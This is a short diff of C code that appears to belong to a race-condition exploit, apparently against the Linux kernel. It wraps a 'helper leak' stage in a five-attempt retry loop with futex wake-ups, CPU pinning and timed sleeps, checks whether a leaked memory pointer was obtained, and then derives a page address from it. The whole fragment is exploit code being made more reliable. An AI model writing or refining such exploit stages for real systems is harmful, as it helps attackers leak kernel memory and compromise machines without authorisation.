@@ -198,11 +198,18 @@ static void helper_main(struct hshm *h) {
     if (getppid() == 1) _exit(0);
     pin_cpu(g_cpu);
     struct ks_out lo;
-    memset(&lo, 0, sizeof lo);
-    ks_worker(&lo);
+    int ok = 0;
+    for (int attempt = 0; attempt < 5 && !ok; attempt++) {
+        memset(&lo, 0, sizeof lo);
+        ks_worker(&lo);
+        g_quit = 1;
+        if (g_pile) futex_wake(g_pile, FUTEX_WAKE_PRIVATE, 0x7fffffff);
+        usleep(250000);
+        if (lo.mm && lo.model_ok == 1) ok = 1;
+        else printf("[rc] helper leak attempt %d rejected, retrying\n", attempt);
+        fflush(stdout);
+    }
     g_hmm = lo.mm;
-    if (g_pile) futex_wake(g_pile, FUTEX_WAKE_PRIVATE, 0x7fffffff);
-    usleep(150000);
     if (g_arena) {
         g_hpage = ((uint64_t)(uintptr_t)g_arena) + 4096;
         g_arena[4096] = 1;
